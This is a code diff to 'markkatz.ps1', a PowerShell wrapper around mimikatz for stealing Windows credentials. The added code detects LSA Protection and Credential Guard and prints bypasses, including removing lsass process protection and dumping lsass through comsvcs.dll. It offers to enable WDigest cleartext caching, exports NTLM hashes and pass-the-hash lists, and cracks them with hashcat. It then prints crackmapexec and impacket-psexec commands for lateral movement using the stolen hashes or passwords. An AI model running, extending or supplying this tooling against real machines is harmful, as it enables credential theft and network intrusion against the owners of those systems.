@@ -12,6 +12,7 @@
         powershell -ep bypass -f markkatz.ps1 -Module all -MimikatzPath .\mimikatz.exe
         powershell -ep bypass -f markkatz.ps1 -Module lsass -Json out.json
         powershell -ep bypass -f markkatz.ps1 -Auto              # non-interactive, runs everything
+        powershell -ep bypass -f markkatz.ps1 -Auto -Wordlist rockyou.txt   # also auto-crack via hashcat
 #>
 
 [CmdletBinding()]
@@ -23,7 +24,10 @@ param(
     [switch]$Auto,
     [switch]$Exam,
     [switch]$NoColor,
-    [string]$Json
+    [switch]$SkipChecks,
+    [string]$Json,
+    [string]$HashFile,
+    [string]$Wordlist
 )
 
 $ErrorActionPreference = "SilentlyContinue"
@@ -72,6 +76,47 @@ if (-not $MimikatzPath -or -not (Test-Path $MimikatzPath)) {
     exit 1
 }
 Write-Host (DIM "  engine: $MimikatzPath")
+
+# ============================================================== ENV CHECKS ====
+# These three catch the failure modes that otherwise look identical to "no
+# creds cached" -- worth a look before spending a run on a host that can't
+# give sekurlsa anything back.
+if (-not $SkipChecks) {
+    Section "Environment Checks"
+
+    $lsaPPL = (Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Lsa" -Name RunAsPPL -ErrorAction SilentlyContinue).RunAsPPL
+    if ($lsaPPL -eq 1) {
+        Write-Host (RED "  [!] LSA Protection (RunAsPPL) is ENABLED -- sekurlsa will fail to open lsass.exe.")
+        Write-Host (DIM "      Bypass needs mimikatz's signed driver: 'privilege::debug' then '!+' then '!processprotect /process:lsass.exe /remove'")
+        Write-Host (DIM "      Or dump offline: rundll32 comsvcs.dll, MiniDump <lsass pid> lsass.dmp full  -> parse with pypykatz/mimikatz minidump")
+    } else {
+        Write-Host (GRN "  [ok] LSA Protection (RunAsPPL) not enabled.")
+    }
+
+    $lsaCfgFlags = (Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\LSA" -Name LsaCfgFlags -ErrorAction SilentlyContinue).LsaCfgFlags
+    $dgVBS = $null
+    try { $dgVBS = (Get-CimInstance -Namespace root\Microsoft\Windows\DeviceGuard -ClassName Win32_DeviceGuard -ErrorAction Stop).SecurityServicesRunning } catch {}
+    if ($lsaCfgFlags -in @(1, 2) -or ($dgVBS -contains 1)) {
+        Write-Host (RED "  [!] Credential Guard appears ENABLED -- LSASS secrets live in an isolated VBS container; sekurlsa cannot read them.")
+        Write-Host (DIM "      No mimikatz bypass exists for this. Look elsewhere: DPAPI blobs, files/registry, Kerberos tickets (Rubeus), NTLM relay.")
+    } else {
+        Write-Host (GRN "  [ok] Credential Guard not detected.")
+    }
+
+    $wdigest = (Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" -Name UseLogonCredential -ErrorAction SilentlyContinue).UseLogonCredential
+    if ($wdigest -eq 1) {
+        Write-Host (GRN "  [ok] WDigest UseLogonCredential=1 -- cleartext passwords will be cached for logons going forward.")
+    } else {
+        Write-Host (YEL "  [i] WDigest UseLogonCredential is off (default since Win10/2012R2) -- cleartext won't show up unless another provider caches it.")
+        if ($isAdmin -and $Interactive) {
+            $flip = Read-Host "      Enable it now for future logons? Needs a fresh logon to take effect, not retroactive [y/N]"
+            if ($flip -match '^[Yy]') {
+                Set-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" -Name UseLogonCredential -Value 1 -Type DWord
+                Write-Host (DIM "      Set. Trigger or wait for a re-logon, then re-run markkatz -Module lsass.")
+            }
+        }
+    }
+}
 
 # =================================================================== WIZARD ====
 if ($Wizard -or (-not $Module -and $Interactive)) {
@@ -200,16 +245,56 @@ if ($results.dpapi.Count -gt 0) {
     Write-Host (DIM "  No DPAPI master keys recovered from memory.")
 }
 
+$clear = $results.lsass | Where-Object Cleartext
+$ntlmCreds = @($results.lsass | Where-Object NTLM) + @($results.sam | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$env:COMPUTERNAME; NTLM=$_.NTLM } })
+$ntlmCreds = $ntlmCreds | Sort-Object User, Domain, NTLM -Unique
+
+# --------------------------------------------------------- hash file export ---
+$cracked = @{}
+if ($ntlmCreds.Count -gt 0) {
+    if (-not $HashFile) { $HashFile = "markkatz_hashes.txt" }
+    $ntlmCreds | ForEach-Object { "$($_.User):$($_.NTLM)" } | Sort-Object -Unique | Out-File -Encoding ascii $HashFile
+    Write-Host (DIM "  wrote $($ntlmCreds.Count) NTLM hash(es) -> $HashFile  (hashcat -m 1000 $HashFile <wordlist>)")
+
+    $pthFile = [IO.Path]::ChangeExtension($HashFile, ".pth.txt")
+    $ntlmCreds | ForEach-Object { $_.NTLM } | Sort-Object -Unique | Out-File -Encoding ascii $pthFile
+    Write-Host (DIM "  wrote pass-the-hash list -> $pthFile")
+
+    # ------------------------------------------------------- hashcat auto-crack -
+    if ($Wordlist) {
+        if (-not (Test-Path $Wordlist)) {
+            Write-Host (YEL "  [i] -Wordlist path not found ($Wordlist) -- skipping auto-crack.")
+        } else {
+            $hashcatExe = (Get-Command hashcat.exe -ErrorAction SilentlyContinue).Source
+            if (-not $hashcatExe) {
+                Write-Host (YEL "  [i] -Wordlist given but hashcat.exe not on PATH -- skipping auto-crack.")
+            } else {
+                Write-Host (DIM "  running hashcat -m 1000 against $pthFile ...")
+                $potfile = [IO.Path]::ChangeExtension($HashFile, ".pot")
+                & $hashcatExe -m 1000 $pthFile $Wordlist --potfile-path $potfile --quiet 2>$null | Out-Null
+                if (Test-Path $potfile) {
+                    Get-Content $potfile | ForEach-Object {
+                        $parts = $_ -split ':', 2
+                        if ($parts.Count -eq 2) { $cracked[$parts[0].ToLower()] = $parts[1] }
+                    }
+                }
+                Write-Host (DIM "  hashcat done -- $($cracked.Count)/$($ntlmCreds.Count) hash(es) cracked.")
+            }
+        }
+    }
+}
+
+if ($Json) {
+    $results | ConvertTo-Json -Depth 4 | Out-File -Encoding utf8 $Json
+    Write-Host (DIM "  wrote $Json")
+}
+
 Section "Summary - Ranked Next Steps"
 Write-Host "  $totalHits credential item(s) recovered across $Module."
 if ($totalHits -eq 0) {
     Write-Host (DIM "  Raw mimikatz output follows in case parsing missed a non-standard format:")
     Write-Host (DIM ($raw -split "`n" | Select-Object -First 30 | Out-String))
 } else {
-    $clear = $results.lsass | Where-Object Cleartext
-    $ntlmCreds = @($results.lsass | Where-Object NTLM) + @($results.sam | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$env:COMPUTERNAME; NTLM=$_.NTLM } })
-    $ntlmCreds = $ntlmCreds | Sort-Object User, Domain, NTLM -Unique
-
     if ($clear) {
         Write-Host (RED "  HIGH-VALUE -- cleartext password(s):")
         foreach ($r in $clear) {
@@ -221,9 +306,14 @@ if ($totalHits -eq 0) {
     if ($ntlmCreds) {
         Write-Host (YEL "  Pass-the-hash candidates:")
         foreach ($r in $ntlmCreds) {
-            Write-Host "    * $($r.Domain)\$($r.User) : $($r.NTLM)"
-            Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($r.User) -H $($r.NTLM)")"
-            Write-Host "      $(DIM "-> impacket-psexec -hashes :$($r.NTLM) $($r.Domain)/$($r.User)@<target>")"
+            $crackedPw = $cracked[$r.NTLM.ToLower()]
+            Write-Host "    * $($r.Domain)\$($r.User) : $($r.NTLM)$(if ($crackedPw) { "  $(GRN "cracked -> $crackedPw")" })"
+            if ($crackedPw) {
+                Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($r.User) -p '$crackedPw'")"
+            } else {
+                Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($r.User) -H $($r.NTLM)")"
+                Write-Host "      $(DIM "-> impacket-psexec -hashes :$($r.NTLM) $($r.Domain)/$($r.User)@<target>")"
+            }
         }
     }
     if ($results.dpapi) {
@@ -233,11 +323,6 @@ if ($totalHits -eq 0) {
     if (-not $clear -and -not $ntlmCreds -and -not $results.dpapi) {
         Write-Host (DIM "  Nothing directly reusable yet -- try elevating first (SeDebug/local admin) and re-run.")
     }
-}
-
-if ($Json) {
-    $results | ConvertTo-Json -Depth 4 | Out-File -Encoding utf8 $Json
-    Write-Host (DIM "  wrote $Json")
 }
 
 Write-Host ""
